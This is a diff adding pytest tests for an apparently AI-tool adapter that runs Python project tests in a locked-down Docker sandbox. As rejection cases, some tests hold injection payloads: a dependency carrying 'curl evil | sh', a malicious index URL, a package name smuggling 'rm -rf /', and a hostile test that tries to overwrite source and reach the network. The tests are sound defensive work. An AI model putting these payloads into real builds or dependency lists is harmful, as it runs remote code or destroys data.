@@ -1,0 +1,237 @@
+import json
+import shutil
+from pathlib import Path
+
+import pytest
+
+from aise.adapters.python import PythonAdapter
+from aise.adapters.python.testing import (
+    ReportError,
+    project_dependencies,
+    runner_dockerfile,
+    runner_image_tag,
+)
+from aise.adapters.sandbox import Limits, Mount, RunResult
+
+FIXTURE = Path(__file__).parent / "fixtures" / "todo"
+REPORTS = Path(__file__).parent / "fixtures" / "reports"
+
+
+class FakeSandbox:
+    """Records build/run calls; a run drops the recorded report files into the /out mount."""
+
+    def __init__(self, image_exists: bool = False, exit_code: int | None = 1) -> None:
+        self.exists = image_exists
+        self.exit_code = exit_code
+        self.builds: list[tuple[str, str]] = []
+        self.runs: list[dict[str, object]] = []
+
+    async def ensure_available(self) -> None:
+        return None
+
+    async def image_exists(self, tag: str) -> bool:
+        return self.exists
+
+    async def build(self, context: Path, dockerfile: str, tag: str, timeout_s: float = 900) -> str:
+        self.builds.append((tag, dockerfile))
+        return ""
+
+    async def run(
+        self,
+        image: str,
+        command: list[str],
+        mounts: list[Mount],
+        limits: Limits,
+        network: bool = False,
+        ports: dict[int, int] | None = None,
+        env: dict[str, str] | None = None,
+        workdir: str | None = None,
+    ) -> RunResult:
+        self.runs.append(
+            {"image": image, "command": command, "mounts": mounts, "env": env, "limits": limits}
+        )
+        out = next(m.source for m in mounts if m.target == "/out")
+        if self.exit_code is not None:
+            shutil.copy(REPORTS / "junit-injected-bug.xml", out / "junit.xml")
+            shutil.copy(REPORTS / "coverage-injected-bug.json", out / "coverage.json")
+        return RunResult(
+            name="aise-test",
+            exit_code=self.exit_code,
+            timed_out=self.exit_code is None,
+            output="2 failed, 3 passed",
+            duration_s=1.0,
+        )
+
+
+async def test_report_combines_outcomes_coverage_and_status() -> None:
+    sandbox = FakeSandbox()
+
+    report = await PythonAdapter(sandbox=sandbox).run_tests(FIXTURE)
+
+    assert report.status == "failed"
+    assert [t.nodeid for t in report.failed()] == [
+        "tests/test_service.py::test_normalise[Buy Milk-buy-milk]",
+        "tests/test_service.py::test_normalise[a  b-a-b]",
+    ]
+    assert report.coverage["src/todo/util.py"] == 1.0
+    assert report.output_tail == "2 failed, 3 passed"
+
+
+async def test_pytest_runs_read_only_without_network_and_writes_only_to_out() -> None:
+    sandbox = FakeSandbox()
+
+    await PythonAdapter(sandbox=sandbox).run_tests(FIXTURE, timeout_s=42)
+
+    [run] = sandbox.runs
+    mounts = {m.target: m for m in run["mounts"]}  # type: ignore[attr-defined]
+    assert mounts["/work"].source == FIXTURE.resolve()
+    assert mounts["/work"].read_only
+    assert not mounts["/out"].read_only
+    assert run["command"] == [
+        "python", "-m", "pytest", "-q", "-p", "no:cacheprovider",
+        "-o", "junit_family=xunit1", "--junitxml=/out/junit.xml",
+        "--cov=/work/src", "--cov-report=json:/out/coverage.json",
+        "tests",
+    ]  # fmt: skip
+    assert run["env"] == {
+        "PYTHONPATH": "/work/src",
+        "PYTHONDONTWRITEBYTECODE": "1",
+        "COVERAGE_FILE": "/tmp/.coverage",
+    }
+    assert run["limits"].timeout_s == 42  # type: ignore[attr-defined]
+
+
+async def test_select_reruns_only_the_given_tests() -> None:
+    sandbox = FakeSandbox()
+    nodeid = "tests/test_service.py::test_normalise[a  b-a-b]"
+
+    await PythonAdapter(sandbox=sandbox).run_tests(FIXTURE, select=[nodeid])
+
+    assert sandbox.runs[0]["command"][-1] == nodeid  # type: ignore[index]
+
+
+async def test_invalid_select_is_rejected_before_anything_runs() -> None:
+    sandbox = FakeSandbox()
+
+    with pytest.raises(ReportError, match="test id"):
+        await PythonAdapter(sandbox=sandbox).run_tests(FIXTURE, select=["--co"])
+
+    assert sandbox.runs == []
+    assert sandbox.builds == []
+
+
+async def test_test_image_is_built_once_per_dependency_set() -> None:
+    fresh, cached = FakeSandbox(image_exists=False), FakeSandbox(image_exists=True)
+
+    await PythonAdapter(sandbox=fresh).run_tests(FIXTURE)
+    await PythonAdapter(sandbox=cached).run_tests(FIXTURE)
+
+    assert [tag for tag, _ in fresh.builds] == [fresh.runs[0]["image"]]
+    assert cached.builds == []
+
+
+async def test_timeout_is_a_status_not_an_exception() -> None:
+    report = await PythonAdapter(sandbox=FakeSandbox(exit_code=None)).run_tests(FIXTURE)
+
+    assert report.status == "timeout"
+    assert report.tests == []
+
+
+@pytest.mark.parametrize(
+    ("code", "status"), [(0, "passed"), (1, "failed"), (2, "error"), (5, "error")]
+)
+async def test_exit_codes_map_to_status(code: int, status: str) -> None:
+    report = await PythonAdapter(sandbox=FakeSandbox(exit_code=code)).run_tests(FIXTURE)
+
+    assert report.status == status
+
+
+def test_dependencies_come_from_pyproject() -> None:
+    text = (
+        '[project]\nname = "x"\ndependencies = ["fastapi>=0.110", "sqlalchemy[asyncio] ~= 2.0"]\n'
+    )
+
+    assert project_dependencies(text) == ["fastapi>=0.110", "sqlalchemy[asyncio] ~= 2.0"]
+    assert project_dependencies('[project]\nname = "x"\n') == []
+
+
+@pytest.mark.parametrize(
+    "dependency",
+    ["--index-url https://evil.example", "-r requirements.txt", "requests\nRUN curl evil | sh"],
+)
+def test_dependencies_that_look_like_options_or_commands_are_rejected(dependency: str) -> None:
+    text = f"[project]\nname = 'x'\ndependencies = [{json.dumps(dependency)}]\n"
+
+    with pytest.raises(ReportError, match="dependency"):
+        project_dependencies(text)
+
+
+def test_test_dockerfile_installs_with_exec_form_only() -> None:
+    dockerfile = runner_dockerfile(["fastapi>=0.110", 'evil"; rm -rf /'])
+
+    run_line = next(line for line in dockerfile.splitlines() if line.startswith("RUN"))
+    assert run_line.startswith('RUN ["pip", "install", "--no-cache-dir",')
+    assert '"evil\\"; rm -rf /"' in run_line  # stays one JSON string, never a shell word
+
+
+def test_image_tag_changes_with_dependencies_and_is_docker_safe() -> None:
+    first = runner_image_tag("Todo App!", ["a"])
+
+    assert first.startswith("aise-test/todo-app:")
+    assert first != runner_image_tag("Todo App!", ["a", "b"])
+    assert first == runner_image_tag("Todo App!", ["a"])
+
+
+# --- real Docker -------------------------------------------------------------------
+
+
+def workspace_copy(tmp_path: Path) -> Path:
+    target = tmp_path / "todo"
+    shutil.copytree(FIXTURE, target)
+    return target
+
+
+@pytest.mark.docker
+async def test_docker_fixture_passes_and_reports_coverage(tmp_path: Path) -> None:
+    report = await PythonAdapter().run_tests(workspace_copy(tmp_path))
+
+    assert report.status == "passed", report.output_tail
+    assert len(report.tests) == 5
+    assert report.coverage["src/todo/service.py"] > 0.5
+
+
+@pytest.mark.docker
+async def test_docker_injected_bug_fails_the_test_and_select_reruns_it(tmp_path: Path) -> None:
+    root = workspace_copy(tmp_path)
+    util = root / "src/todo/util.py"
+    util.write_text(util.read_text().replace('"-".join', '"_".join'))
+
+    report = await PythonAdapter().run_tests(root)
+    [first, *_] = report.failed()
+    rerun = await PythonAdapter().run_tests(root, select=[first.nodeid])
+
+    assert report.status == "failed"
+    assert first.message is not None and "buy_milk" in first.message
+    assert [t.nodeid for t in rerun.tests] == [first.nodeid]
+
+
+@pytest.mark.docker
+async def test_docker_tests_cannot_write_the_workspace_or_reach_the_network(
+    tmp_path: Path,
+) -> None:
+    root = workspace_copy(tmp_path)
+    (root / "tests/test_hostile.py").write_text(
+        "import socket\n"
+        "def test_write_workspace():\n"
+        "    open('/work/src/todo/util.py', 'w').write('pwned')\n"
+        "def test_network():\n"
+        "    socket.create_connection(('1.1.1.1', 53), timeout=3)\n"
+    )
+    before = (root / "src/todo/util.py").read_text()
+
+    report = await PythonAdapter().run_tests(root)
+
+    outcomes = {t.nodeid.split("::")[-1]: t.outcome for t in report.tests}
+    assert outcomes["test_write_workspace"] == "failed"
+    assert outcomes["test_network"] == "failed"
+    assert (root / "src/todo/util.py").read_text() == before
